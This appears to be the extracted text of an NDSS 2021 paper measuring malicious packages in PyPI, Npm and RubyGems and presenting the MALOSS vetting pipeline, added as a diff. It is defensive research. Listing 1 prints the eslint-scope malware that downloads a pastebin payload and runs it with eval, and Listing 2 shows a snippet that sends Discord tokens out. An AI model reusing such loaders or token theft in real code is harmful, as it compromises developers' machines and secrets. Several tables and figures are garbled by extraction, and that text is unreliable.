@@ -1,0 +1,1205 @@
+Towards Measuring Supply Chain Attacks on
+Package Managers for Interpreted Languages
+
+Ruian Duan, Omar Alrawi, Ranjita Pai Kasturi, Ryan Elder,
+Brendan Saltaformaggio, and Wenke Lee
+Georgia Institute of Technology
+
+Abstract—Package managers have become a vital part of the
+modern software development process. They allow developers
+to reuse third-party code, share their own code, minimize their
+codebase, and simplify the build process. However, recent reports
+showed that package managers have been abused by attackers to
+distribute malware, posing significant security risks to developers
+and end-users. For example, eslint-scope, a package with
+millions of weekly downloads in Npm, was compromised to steal
+credentials from developers. To understand the security gaps
+and the misplaced trust that make recent supply chain attacks
+possible, we propose a comparative framework to qualitatively
+assess the functional and security features of package managers
+for interpreted languages. Based on qualitative assessment, we
+apply well-known program analysis techniques such as metadata,
+static, and dynamic analysis to study registry abuse. Our initial
+efforts found 339 new malicious packages that we reported to
+the registries for removal. The package manager maintainers
+confirmed 278 (82%) from the 339 reported packages where three
+of them had more than 100,000 downloads. For these packages we
+were issued official CVE numbers to help expedite the removal of
+these packages from infected victims. We outline the challenges
+of tailoring program analysis tools to interpreted languages and
+release our pipeline as a reference point for the community to
+build on and help in securing the software supply chain. I. INTRODUCTION
+
+Many modern web applications rely on interpreted pro-
+gramming languages because of their rich libraries and pack-
+ages. Registries (also known as package managers) like PyPI,
+Npm, and RubyGems provide a centralized repository that
+developers can search and install add-on packages to help in
+development. For example, developers building a web appli-
+cation can rely on Python web frameworks like Django [1],
+Web2py [2], and Flask [3] to provide boilerplate code for rapid
+development. Not only have registries made the development
+process more efficient, but also they have created a large
+community that collaborates and shares open-source code. Unfortunately, miscreants have found ways to infiltrate these
+communities and infect benign popular packages with mali-
+cious code that steal credentials [4], install backdoors [5], and
+even abuse compute resources for cryptocurrency mining [6]. The impact of this problem is not isolated to small one-off
+web apps, but large websites, enterprises, and even government
+
+Network and Distributed Systems Security (NDSS) Symposium 2021
+21-24 February 2021, San Diego, CA, USA
+ISBN 1-891562-66-5
+https://dx.doi.org/10.14722/ndss.2021.23055
+www.ndss-symposium.org
+
+organizations that rely on open-source interpreted program-
+ming languages for different internal and external applications. Attackers can infiltrate well-defended organization by simply
+subverting the software supply chain of registries. For exam-
+ple, eslint-scope [4], a package with millions of weekly
+downloads in Npm, was compromised to steal credentials
+from developers. Similarly, rest-client [5], which has over
+one hundred million downloads in RubyGems, was compro-
+mised to leave a Remote-Code-Execution (RCE) backdoor
+on web servers. These attacks demonstrate how miscreants
+can covertly gain access to a wide-range of organizations by
+carrying out a software supply chain attack. Security researchers [7] are aware of these attacks and have
+proposed several solutions to address the rise of malicious
+software in registries. Zimmermann et al. [8] systematically
+studied 609 known security issues and revealed a large attack
+surface in the Npm ecosystem. BreakApp [9], on the other
+hand, isolates untrusted packages, which addresses credential
+theft and prevents access to sensitive data, but does not
+stop cryptocurrency mining or backdoors. Additionally, many
+solutions [10]–[12] assume inherent trust and focus on finding
+bugs in packages rather than malicious packages. To make
+matters worse, some attacks are very sinister and use social
+engineering techniques [13], [14] to disguise themselves by
+first publishing a “useful” package, then waiting until it is used
+by their target to update it and include malicious payloads. Although, many security researchers are actively investigating
+attacks on registries and proposing solutions, these approaches
+seem to be ad-hoc and one-off solutions. A better approach is
+to understand the extent of the software supply chain abuse and
+how miscreants are taking advantage of them. The approach
+must be grounded to allow an objective comparison between
+the different registry ecosystem. To this end, we propose a framework that highlights key
+functionality, security mechanisms, stakeholders, and remedi-
+ation techniques to comparatively analyze different registry
+ecosystems. We use our framework to look at what features
+registries provide, what security principles are enforced, how is
+trust delegated between different parties, and what remediation
+and contingency plans registries have in place for post-attack. We leverage our findings to provide practical action items that
+registry maintainers can enforce using pre-existing tools and
+security principles that will improve the security of the overall
+package management ecosystem. Using well-known program
+analysis techniques, we build MALOSS, a custom pipeline
+tailored for interpreted languages that we use to empirically
+study the security of package managers. We make this pipeline
+
+public 1 for the community to use as a reference or starting
+point to help analyze and identify suspicious packages. integration and continuous deployment (CI/CD) pipeline to
+automate the release process (i.e., build and deploy). We use our pipeline MALOSS to study over one million
+packages from PyPI, Npm, and RubyGems and identified 7
+malicious packages in PyPI, 41 malicious packages in Npm,
+and 291 malicious packages in RubyGems. We reported these
+packages to registry maintainers and had 278 of them removed,
+over 82%. Three of the reported malicious packages had
+over 100K installs and they were assigned an official CVE
+number. We present an in-depth case study to demonstrate the
+utility of our framework and demonstrate the sophistication of
+these malicious packages and present their infection vectors,
+capabilities, and persistence. Moreover, to study the impact
+the malicious packages, we use passive-DNS data to estimate
+how wide spread the installation of these malicious packages. Finally, we propose actionable steps to help improve the overall
+security of package managers and protect the software supply
+chain such as adding typo detection at
+the client-side to
+minimize accidental errors of developers. Developers. Developers manage the app development frame-
+work and are consumers of the published packages. They
+are responsible for finding the right packages to use in their
+software and releasing their products to end-users. Devs focus
+on developing unique features in their software and reuse
+packages from registries for common functionalities. Also,
+Devs need to address issues of reused packages, such as known
+vulnerabilities and incompatibilities. End-users. Although not directly interacting with registries,
+end-users are still an important stakeholder in the ecosystem. Users are at the downstream and use services or applications
+from Devs on browsers, mobile devices or Internet-of-Things
+(IoT) devices. Users are eventually customers that pay and
+fuel the whole ecosystem, however, they have no control of
+software except feedback channels and can be affected by
+upstream security issues. II. BACKGROUND
+
+B. An Overview of Registry Abuse
+
+Registries are platforms for code sharing and play an essen-
+tial role in the software development process. We start by intro-
+ducing the four primary stakeholders involved in developing,
+managing and using packages from registries, namely Registry
+Maintainers (RMs), Package Maintainers (PMs), Developers
+(Devs) and End-users (Users). We then present an overview of
+registry abuse and show that existing studies cannot address
+the rising trend of supply chain attacks. We further dive into
+the security gaps and identify challenges in securing registries. A. Primary Stakeholders
+
+We sketch the characteristics of primary stakeholders and
+their simplified relationships in the package manager ecosys-
+tem in Figure 1. Note that the stakeholders are roles, which
+can be assigned to a single person. Registry Maintainers. Registry maintainers manage the
+registry maintaining framework and are responsible for run-
+ning registries, which are centralized repositories that host
+packages developed by PMs. Registries provide search and
+install capabilities for Devs to help organize packages in a
+central repository. Registries generally consists of two parts:
+a web application that manages and serves packages (e.g.,
+pypi.org) and a client application that provides easy access
+to the package (e.g., pip).Registry maintainers require PMs to
+signup before they are allowed to publish (i.e., authenticated
+write) their package. On the other hand, Devs can query and
+install (read) from the registry with or without signup. Package Maintainers. Package maintainers manage the pack-
+age maintaining framework and are responsible for develop-
+ing, maintaining and managing packages. Package maintainers
+typically use a code hosting platform like GitHub to manage
+their development and collaborate with other contributing
+developers. They may receive pull requests from contributors
+interested in their projects, thus allowing community support
+for enhancement and maintenance. They can use a continuous
+
+1https://github.com/osssanitizer/maloss
+
+We present a selected list of supply chain attacks in
+Figure 2, spanning across different types of registries (e.g. interpreted languages, system-wide). In 2016, Tschacher [7]
+demonstrated a proof-of-concept attack against package man-
+agers. The attack used typosquatting, which is a technique
+that misspells the name of a popular package and waits for
+users installing the popular package to typo the name (hence
+typosquatting) resulting in the installation of the malicious
+package instead. As of August 2019, there were more than 300
+malicious packages reported and removed in different registries
+(PyPI, Npm, RubyGems, etc.). In Figure 3, we aggregate the
+number of malicious packages uploaded into registries and
+their corresponding download counts by year of uploading. We
+note that these counts are documented/detected attacks, which
+is a subset of all the attacks (known and unknown). Figure 3
+shows that the year of 2018 alone saw more than 100 malicious
+packages with more than a cumulative 600 million downloads. Typosquatting is just one type of attack, a more recent
+report by Snyk [15], a vulnerability analysis platform, clas-
+sified three types of attacks, namely typosquatting, account
+hijacking, and social engineering. Hijacking is account com-
+promise through credential theft and social engineering is a
+deceptive tactic to trick owners of package repositories to
+transfer ownership. The report highlights that typosquatting
+is the most common attack tactic because most registries do
+not enforce any security policies as shown by Loden [16]. Account hijacking takes place because of weak credentials
+that attackers can guess and social engineering attacks exploit
+the collaborative nature of open-source projects as seen in
+the focus of
+many attacks [13], [14], [17]. Unfortunately,
+the community has been on finding bugs in package code
+through platforms like Synode [10], NodeCure [11], and
+ReDoS [12]. Recent efforts by BreakApp [9] use runtime
+isolation of untrusted packages, but suffers from practicality
+due to required developer efforts, and cannot deal with attacks
+such as cryptojacking. Registry maintainers are aware of these
+issues and have taken initiative to implement some security
+enhancements such as package signing [18] and two-factor
+authentication (2FA) [19]. Despite these commendable efforts,
+
+2
+
+Fig. 1: Simplified relationships of stakeholders and threats in the package manager ecosystem. Fig. 2: Selected supply chain attacks on package managers sorted by date of reporting. Fig. 3: The number of malware and
+their downloads aggregated by year
+of uploading as of August 2019. Figure 3 shows the number of malicious packages in registries
+is on the rise. C. Challenges in Securing Registries
+
+To combat supply chain attacks against package managers,
+in-depth analysis of the ecosystem is needed to understand
+which part is being abused, who are responsible, how can such
+attacks be best prevented and what can be done for remedi-
+ation. Although coming up with ad-hoc fixes for each threat
+can be straightforward, such as 2FA for account compromise,
+it remains challenging to systematically understand weak links
+and propose countermeasures. To achieve this, we propose a
+comparative framework in §III-A to qualitatively analyze the
+PyPI, Npm and RubyGems registries. We chose these package
+managers for interpreted languages since they are popular
+among developers and see the most supply chain attacks. The
+framework clears the fog by systematically analyzing registries
+for their functional, security and remediation features and
+existing attacks for attack vectors and malicious behaviors. One important takeaway from the qualitative analysis is
+that registries currently have little to no review process for
+publishing packages. Therefore, our intuition is that more
+unknown malware should still exist in the wild. To verify
+this, we apply well-known program analysis techniques such as
+metadata, static and dynamic analysis to study registry abuse. However, off-the-shelf tools suffer from accuracy and lack
+of domain knowledge. First, since these packages can have
+a large number of dependencies, directly applying existing
+static analysis tools to them not only incurs significant time
+and space overhead, but also wastes computing resources in
+repeatedly analyzing commonly used packages. For example,
+eslint and electron both reuse over 100 packages on Npm,
+including indirect dependencies. Inspired by StubDroid [20],
+we implement modularized static analysis which summarize
+dependencies into formats for further reuse. Second, these
+packages are written in dynamically typed languages and are
+
+flexible in terms of execution, leading to inaccurate static
+analysis and complicated runtime requirements in dynamic
+analysis. In this study, we take a best effort approach to analyze
+packages for their behaviors and leverage our insights from
+existing supply chain attacks to flag suspicious ones. We then
+iteratively check the results to identify and report malicious
+packages. It’s important to note that we are not trying to
+advance the state-of-the-art in program analysis, but instead
+to compile existing tools into a functional pipeline which the
+community can build upon. Surprisingly, our initial efforts in
+§III-B found 339 new malicious packages, with three of them
+having more than 100,000 downloads. III. METHODOLOGY
+
+A. Qualitative Analysis
+
+Since 2018, we have been tracking supply chain attacks
+on registries, with a focus on PyPI, Npm and RubyGems
+which receives most of the attacks. By mirroring the three
+registries, we obtained samples for 312 reported attacks. To
+analyze these attacks, we propose a framework that enables a
+comparative analysis of the registries to identify root causes
+and security gaps. The framework is inspired by modeling
+the management and development process in the package
+management ecosystem. We outline threats that currently affect
+the ecosystem and show how it applies to our framework. 1) Registry Features: Registries are the core component
+of package manager ecosystems and provide features such as
+package hosting and account protection. We list the features
+of PyPI, Npm and RubyGems in Table I, organized into three
+categories, namely functional, review and remediation. Functional Features. As shown in Figure 1, PMs, as suppli-
+ers, access accounts and publish and manage their packages on
+registries, and Devs, as consumers, select and install packages
+from registries as dependencies. Each registry has different
+
+3
+
+PackageDevelopment ServerBuild & DeployPublic Hosting PlatformContributing DeveloperRegistry Client BinariesnpmpipgemInstallPushPushAuthenticatedPublish21Application Development ServerBuild & DeployInstallDownloadServiceAppRelease3Package Maintaining FrameworkRegistry Maintaining FrameworkApp DevelopmentFrameworkBrowserMobile AppIOT DeviceEnd UserInstall App/Visit Service4Registry Web AppRegistry Web ServerJul 2016Oct 2016Jan 2017Apr 2017Jul 2017Oct 2017Jan 2018Apr 2018Jul 2018Oct 2018Jan 2019Apr 2019Jul 2019Oct 2019rest-client (RubyGems)webmin (SourceForge)purescript (Npm)strong_password (RubyGems)37 typosquatting packages (Npm)electron-native-notify (Npm)48 typosquatting packages (Npm)bootstrap-sass (RubyGems)AndroidAudioRecorder (JCenter)event-stream (Npm)12 typosquatting packages (PyPI)active-support (RubyGems)eslint-scope (Npm)acroread, balz and minergate (AUR)17 backdoored docker images (DockerHub)2048buntu (Snappy)18 typosquatting packages (PyPI)ssh-decorate (PyPI)getcookies (Npm)10 typosquatting packages (PyPI)14 npm packages reported by Duo (Npm)40 typosquatting packages (Npm)typosquatting thesis (Npm/PyPI/RubyGems)050100# of malware20152016201720182019Year105107109# of downloadsTABLE I: Comparative framework for analysis of registries. PyPI
+
+Registries
+Npm RubyGems
+
+Features
+
+s Password
+
+s
+e
+c
+c
+A
+
+h
+s
+i
+l
+b
+u
+P
+
+Access Token
+Public Key Auth
+Multi-Factor Auth
+Upload
+Reference
+Signing
+Typo Guard
+Namespace
+
+e Yank Package
+g
+a
+n
+a
+M
+
+Deprecate Package
+Add Collaborator
+Transfer Ownership
+Reputation
+Code Quality
+Security Practice
+Known Issue
+Typo Detection
+
+t
+c
+e
+l
+e
+S
+
+l Hook
+
+l
+a
+t
+s
+n
+I
+
+Dependency Locking
+Native Extension
+Embedded Binary
+
+M
+
+a Dependency Check
+t
+a
+Update Inspection
+d
+a
+Binary Inspection
+t
+e
+PM Account
+c Stylistic Lint
+Logical Lint
+Suspicious Logic
+
+i
+t
+a
+t
+S
+
+i
+
+c Install
+m
+a
+n
+y
+D
+
+Embedded Binary
+Import
+Functional
+
+e Package
+v
+o
+Publisher
+m
+e
+Installed Package
+R
+PM
+Dependent PM
+Dev
+Advisory DB
+
+y
+f
+i
+t
+o
+N
+
+s
+r
+e
+n
+i
+a
+t
+n
+i
+a
+
+M
+
+e
+g
+a
+k
+c
+a
+P
+
+r
+o
+F
+
+s
+r
+e
+p
+o
+l
+e
+v
+e
+D
+
+r
+o
+F
+
+s
+v
+e
+D
+d
+n
+a
+
+s
+
+M
+P
+
+r
+o
+F
+
+s
+r
+e
+s
+U
+
+,
+s
+v
+e
+D
+
+,
+s
+
+M
+P
+
+l
+a
+n
+o
+i
+t
+c
+n
+u
+F
+
+†
+w
+e
+i
+v
+e
+R
+
+n
+o
+i
+t
+a
+i
+d
+e
+m
+e
+R
+
+(cid:32)
+(cid:72)(cid:35)
+(cid:35)
+(cid:72)(cid:35)
+(cid:32)
+(cid:35)
+(cid:72)(cid:35)
+(cid:35)
+(cid:35)
+(cid:72)(cid:35)
+(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:32)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:32)
+(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:32)
+(cid:32)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+, enforced -
+
+(cid:32)
+(cid:32)
+(cid:35)
+(cid:72)(cid:35)
+(cid:32)
+(cid:35)
+(cid:72)(cid:35)
+(cid:32)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:32)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:32)
+(cid:32)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:32)
+
+(cid:32)
+(cid:32)
+(cid:35)
+(cid:72)(cid:35)
+(cid:32)
+(cid:35)
+(cid:72)(cid:35)
+(cid:32)
+(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:32)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:32)
+(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:32)
+(cid:32)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:35)
+(cid:32)
+
+unsupported -
+
+, optional -
+† The review features are unavailable in these registries and are
+compiled by the authors based on existing malware detection literature. (cid:72)(cid:35)
+
+(cid:32)
+
+(cid:35)
+
+ways of installation on Devs’ system and code shipping capa-
+bilities for PMs. Access refers to how registries authenticate
+PMs to publish a package. We look at account security-
+related features such as public-key authentication and multi-
+factor authentication (MFA). Publish refers to how packages
+are packaged and released to registries. We look at release
+approaches such as upload by PMs and reference through
+package development repository. We also look at packaging
+features such as signing and naming rules such as typo guard. Manage refers to how packages are managed and what con-
+trols are allowed on packages. Controls can include removing
+the package by version, deprecating the package, or adding
+authorized collaborators. Select refers to rating or reputation
+score that helps Devs select which packages to trust and add
+as dependencies. We look at criteria related to the rating and
+reputation of repositories and authors. Install refers to how
+packages are installed by Devs. We look at features such
+as install hooks which can run additional code, dependency
+locking which can specify secure dependencies, and if the
+package can contain proprietary code. 4
+
+Review Features. We define review features that registries
+can implement to proactively secure user access and detect
+vulnerable and malicious packages. Unfortunately, none of
+them are currently supported. Metadata refers to metadata
+analysis of a given package, which includes dependency analy-
+sis, author information, update history, and additional packaged
+components. Static refers to performing lint for stylistic and
+logical code analysis. This can include finding vulnerable or
+malicious code. Also, it includes scanning binary components
+with anti-virus (AV) solutions. Dynamic refers to analyzing
+behaviors of a package by dynamically executing it and
+monitoring suspicious behaviors, such as network connections
+and suspicious file accesses. Remediation Features. Once RMs have identified abnormal
+signals that warrant further investigation, a security team
+investigates the incident case and carries out removal and
+notification. Remove refers to how proactive RMs are with
+removing a package based on a report. Basic operations include
+removing the affected package and disabling the publisher’s
+account, while proactive operations include removing from
+installed packages. Notify refers to the mechanism in which
+RMs notify the public of the offending package. This includes
+how do they notify. For example, RMs can create an issue on
+the git repo to notify PMs, or alternatively, contact PMs via
+email. This also includes whom do they notify. For example,
+RMs can notify public victims such as PMs of the offend-
+ing package and its dependents. More proactive notifications
+would seek to notify Devs and publishing advisories to inform
+other dependents and suggest fixes. We manually evaluated each feature under the functional
+section in Table I. For the review and remediation features
+we contacted registry maintainers directly to report malicious
+packages that we identified with our pipeline. Based on our
+information exchange, we noted their responses such as what
+they have in place to detect or flag suspicious packages,
+and document them in the review and remediation section of
+Table I. Moreover, we collected information from presentations
+and blogs that disclosed the security practices of registries. 2) Threat Model: As highlighted in Figure 1, we consider
+supply chain attacks that aim at exploiting upstream stakehold-
+ers (i.e. PMs and RMs) in the package manager ecosystem, to
+amplify their impacts on downstream stakeholders (i.e. Devs
+and Users). We investigate existing reports of supply chain
+attacks and elaborate on their attack vectors and malicious
+behaviors. Attack Vectors. Several threats subvert the package man-
+agement supply chain ecosystem. We define them as follows
+and annotate them with attack numbers in Figure 1. Registry
+Exploitation 4 refers to exploiting a vulnerability in the
+registry service that hosts all the packages and modifying or
+inserting malicious code [21], [22]. Typosquatting 3 refers
+to packages that have misspelled names similar to popular
+packages in hope that Devs incorrectly specify their package
+instead of the intended package [7], [16], [23]. This also in-
+cludes squatting popular names across registries and platforms
+(also called package masking [24]), in the hope that Devs
+falsely assume their presence on a particular registry [25],
+[26]. Publish 3 refers to directly publishing packages with-
+out expectation of typos. This can be used for bot tracking
+
+or malware-hosting [27]. Account Compromise 3 refers to
+compromising accounts of PMs on the registry portal, allowing
+the attacker to replace the package with a malicious package or
+release malicious versions [4], [5], [28]–[30]. Infrastructure
+Compromise 2 refers to the compromise of development,
+integration and deployment infrastructure of PMs, allowing the
+attacker to inject malicious code into packages [31]. Disgrun-
+tled Insider 1 refers to authorized PMs that insert malicious
+code or attempt to sabotage the package development [32]. Malicious Contributor 1 refers to a benign package that
+receives a bug fix or an improvement that includes additional
+vulnerable or malicious code [14]. Ownership Transfer 1 3
+refers to packages that are abandoned and reclaimed or the
+original owner transfers responsibility to new owners for future
+development [13], [17]. The transfer can happen both at code
+hosting sites and registries. Malicious Behaviors. In supply chain attacks, we consider
+victims as downstream stakeholders such as Devs and Users in
+Figure 1. Devs can be exploited directly to steal their creden-
+tials or harm their infrastructure, and indirectly as a channel to
+reach Users through their applications or services. Users can be
+exploited to steal their credentials or harm their devices. We
+refer to descriptions of existing malware in advisories [33]
+and blogs [15] and summarize their malicious behaviors as
+follows. Stealing refers to harvesting sensitive information and
+sending them back to attackers. Various types of information
+can be collected or stolen, ranging from less-sensitive machine
+identifiers which can be used for tracking sensitive informa-
+tion [34] including secret tokens [4], cryptocurrencies [14],
+passwords and even credit cards which may lead to further
+compromise or financial loss. Backdoor refers to leaving a
+code execution backdoor on victim machines. The backdoor
+can be implemented in various ways. It can be code generation
+(e.g. eval) of a specific attribute (e.g. cookie) [29], a specific
+payload [5], or a reverse shell that allows any command [35]. Sabotage refers to the destroying of system or resources. This
+is less severe in the browser due to isolation, but critical on
+developer infrastructure and end-user devices. This can be
+done for profit and fun. The common thing is to destroy the
+system by removing or encrypting the filesystem and ask for
+money (ransomware) [27]. Cryptojacking refers to exploiting
+the computing power of victim machines for crypto-mining. The cryptojacking behavior [6] is a rising family of malware
+that is also seen in browsers [36] and other platforms [35],
+[37]. Virus refers to spreading malware by leveraging the fact
+that a person can be Devs and PMs at the same time to
+infect packages maintained by him [38]. Malvertising refers
+to exploiting end-users who visit compromised websites or
+use compromised apps to click ads associated to the attack-
+ers’ publisher accounts, which drives revenue for them [39]. Proof-of-concept refers to packages without real harm, but
+rather proof-of-concept that aims at demonstrating something
+malicious can be done [38]. 3) Security Gaps and Broken Trust: We further analyze
+the previously enumerated threats under the supply chain
+model in Figure 1. Registry exploitation is caused by the
+implementation errors of RMs, but it is hard to launch and
+rarely seen. Typosquatting and publish are caused by the
+implicit trust in PMs by RMs to act benignly. Account com-
+promise is caused by careless PMs and missing support of
+
+TABLE II: Trust model changes for stakeholders in the pack-
+age manager ecosystem. Cs
+→
+
+(cid:32)
+
+SH/T
+PMs
+RMs
+Devs
+Users
+
+PMs
+→
+→
+
+(cid:72)(cid:35) (cid:32)
+(cid:32)
+
+(cid:72)(cid:35)
+(cid:72)(cid:35)
+
+RMs
+
+Devs
+
+Users
+
+→
+
+(cid:32)
+
+(cid:72)(cid:35)
+
+(cid:32)
+
+(cid:32)
+
+(cid:35)
+
+no trust -
+
+(cid:32)
+, complete trust -
+SH: Stakeholder, T: Trustee, Cs: Contributors
+
+, majority trust -
+
+(cid:72)(cid:35)
+
+(cid:35)
+
+(cid:32)
+
+MFA and abnormal account detection by RMs. Infrastructure
+compromise, disgruntled insider and malicious contributor are
+caused by insufficient security mechanism of PMs and implicit
+trust in PMs by RMs to secure their code and infrastructure. Ownership transfer is caused by the implicit trust in new
+owners by PMs and RMs to act benignly. The security gaps require enhancement to the ecosystem
+and are straightforward to fix. For example, as shown in Ta-
+ble I, RMs can support or enforce features such as 2FA access
+for account protection, reference (webhook-based) publish for
+consistency between code hosting service and registries, and
+typo detection on the client side for intent verification. In
+addition, PMs and RMs can limit the owners who can manage
+package releases, especially for popular ones, to minimize risks
+for the ecosystem. To better understand the broken trust, we listed the trust
+model changes for stakeholders in Table II. RMs are central
+authorities in the ecosystem, so PMs and Devs would have to
+trust RMs to act benignly and responsibly. But on the contrary,
+although RMs can still trust the majority of PMs and Devs
+as a community, RMs should not trust all of them due to
+potential attackers. PMs interact with contributors and other
+PMs and should also weaken their trust to majority trust or
+reputation-based trust, due to potential malicious contributors
+and disgruntled insiders. Devs and Users, as downstream users
+in the ecosystem, would have to trust the benign intent of
+upstream stakeholders, although they may add some security
+mechanisms for protection. On the other hand, Devs interact
+with Users from the Internet and have no trust in them. B. Empirical Measurement
+
+Our qualitative analysis shows that the three registries cur-
+rently have little to no review process for publishing packages
+and existing supply chain attacks are mainly reported by the
+community without automation. Intuitively, we expect more
+unknown attacks still exist in the wild. Therefore, we apply
+well-known program analysis techniques such as metadata,
+static and dynamic analysis to spot new malware within
+registries. It’s important to note that we are not inventing
+new program analysis techniques, but rather leveraging insights
+from existing attacks to compile a functional vetting pipeline
+for analyzing packages and spotting potential attacks. We present the workflow and internal components of the
+vetting pipeline MALOSS in Figure 4, which consists of
+four components: metadata analysis, static analysis, dynamic
+analysis, and true positive verification. Packages from registries
+are processed by the three analysis components to generate
+intermediate reports which reveal suspicious activities. We
+
+5
+
+Fig. 4: The workflow and internal components of the vetting pipeline. Fig. 5: Interactions between pack-
+ages and the underlying system. curate a list of heuristics rules from reported attacks for
+package filtering and labeling, which are iteratively improved
+when encountering false positives. 1) Metadata Analysis: Metadata analysis focuses on col-
+lecting auxiliary information (e.g. package name, author, re-
+lease, downloads, and dependencies) of packages and ag-
+gregating them based on different criteria. All information
+are directly retrieved from registry APIs. Metadata analysis
+can flag suspicious packages, as well as identify packages
+similar to known malware. For example, the edit distance
+of package names can help group packages based on their
+names, allowing pinpointing of typosquatting candidates of
+popular packages. The author information can help group
+packages based on authors, allowing identification of packages
+from known malicious authors. Metadata analysis also includes
+checking types of files shipped within packages, to identify
+whether embedded binaries or native extensions are present. 2) Static Analysis: The static analysis focuses on analyzing
+source files of the corresponding interpreted language for each
+package manager and skips embedded binaries and native
+extensions. The analysis consists of three components, manual
+API labeling, API usage analysis, and dataflow analysis. To al-
+low efficient processing given a large number of dependencies,
+we perform modularized analysis using package summaries. Manual API Labeling. As highlighted in Figure 5, we focus
+on four types of runtime APIs in the static analysis, namely,
+network, filesystem, process, and code generation. Network
+APIs allow communication over various protocols such as
+socket, HTTP, FTP, etc. They have been used to leak sensitive
+information [40], fetch malicious payload [5], etc. Filesystem
+APIs allow file operations such as read, write, chmod, etc. They have been used to leak ssh private keys [40], infect other
+packages [32] etc. Process APIs allow process operations such
+as process creation, termination and permission change. They
+have been used to spawn separate malicious processes [6]. Code generation APIs (CodeGen) allow runtime code genera-
+tion and loading. This includes the infamous eval and others
+like vm.runInContext in Node.js, which have been used to load
+malicious payload [5], [30]. For the runtime of each registry, we manually go through
+their framework APIs and check if they belong to any of the
+above categories. To allow dataflow analysis, we further label
+them as data sources if they can return sensitive or suspicious
+data and data sinks if they can perform suspicious operations
+on inputs. Note that an API can be both a source and a sink,
+e.g. https.post in Node.js can both retrieve suspicious data and
+send out sensitive information. Also, some sink APIs do not
+have to be used with a source to perform malicious behaviors. 1 try{
+2
+
+3
+
+4
+
+5
+
+6
+
+7
+
+8
+
+var https= require (’https ’);
+https.get ({’hostname ’:’pastebin .com ’,path:’/raw/ XLeVP82h
+’,headers :{’User -Agent ’:’Mozilla /5.0 ( Windows NT 6.1;
+rv :52.0) Gecko /20100101 Firefox /52.0 ’,Accept :’text/html
+, application /xhtml+xml , application /xml;q=0.9 ,*/*;q=0.8 ’
+}},(r)=>{
+
+r. setEncoding (’utf8 ’);
+r.on(’data ’,(c)=>{
+
+eval(c);
+
+});
+r.on(’error ’ ,()= >{});
+
+}).on(’error ’ ,()= >{});
+
+9
+10 } catch(e){}
+
+Listing 1: eslint-scope [4] downloads malicious payload
+via https.get and executes via eval. 1 const request = require (’request ’);
+2 ... 3 login(token = this.token) {
+4
+
+try {
+
+5
+
+6
+
+7
+
+8
+
+request ({
+
+... form: { ’token ’: token }
+
+}, (err , res , body) => { if (err) {}; }); }
+
+... 9
+10 }
+
+Listing 2: discord.js-user [41] steals discord tokens via its
+dependency request. For example, fs.rmdir in Node.js is a sink and raises a warning
+if its argument comes from user input. But even without a
+source, fs.rmdir can be used to sabotage user machines by
+hardcoding the input path to the root folder. Hence, we need
+to identify both suspicious APIs and their flows. Table V (in
+Appendix) shows the manual labeling results in more detail. API Usage Analysis. We parse source files of packages
+into Abstract Syntax Trees (AST) using state-of-the-art li-
+braries [42]–[45] and search for usage of manually labeled
+APIs in AST. For APIs in the global namespace (e.g. eval
+for Python), we match them against function calls using their
+names. For APIs that are static methods of classes or exported
+functions of modules (e.g. vm.runInContext for Node.js), we
+identify their usage by tracking aliases of classes or modules
+and matching their full names. For APIs that are instance
+methods of classes, since identifying them in dynamically
+typed languages is an open problem, we make a trade-off
+and identify their usage in two ways: method name only and
+method name with the default instance name. Although the
+former can overestimate and the latter can have both false
+positives and false negatives, we argue that
+they are still
+useful in estimating API usage. For example, by processing
+the malicious code snippet of eslint-scope in Listing 1,
+we can identify static method https.get which downloads the
+
+6
+
+RegistriesPyPINpmRubyGemsDynamic AnalysisEmbeddedbinaryInstallImportFunctionalPackageVersionsPackageInfoStatic AnalysisPackageSummaryManual Labeled APISuspiciousAPI CallSuspiciousDataﬂowMetadata AnalysisPackageAuthorPackageReleasePackageDependencyDownloadHistoryTrue Positive VeriﬁcationSuspiciousPackagesMaliciousPackagesManual CheckManual Rule UpdateManual Heuristic RulesOperating SystemPackage XLibrariesRuntime EnvironmentNetworkFilesystemProcessCodeGenPackage ZSystem CallsLibrary CallsPackage YNative ExtsEmbedded Binsmalicious payload and global function eval which executes it. Besides, packages can have dependencies and invoke sus-
+picious APIs indirectly via functions exported by their depen-
+dencies. For example, discord.js-user shown in Listing 2
+steals discord tokens via its dependency request. An intuitive
+solution for handling indirect API usage is to analyze each
+package together with their dependencies, but this may lead
+to the repeated analysis of common packages and possible
+resource exhaustion given too many dependencies. Therefore,
+to increase efficiency and reduce failures, we perform modu-
+larized API usage analysis which analyzes each package only
+once. We first build a dependency tree of all packages and
+analyze API usage for ones without dependencies. We then
+walk up the dependency tree and combine APIs of packages
+and their dependencies. Let Pk denote the APIs of package
+k, and i denote the packages that k depends on, we compute
+combined APIs of k as ⋃i Pi ⋃ Pk. Dataflow Analysis. To perform dataflow analysis, we survey
+and test open-source tools for each interpreted language and
+choose PyT [46] for Python, JSPrime [47] for JavaScript and
+Brakeman [48] for Ruby. We adapt these tools to analyze
+packages with a customized configuration of sources and sinks,
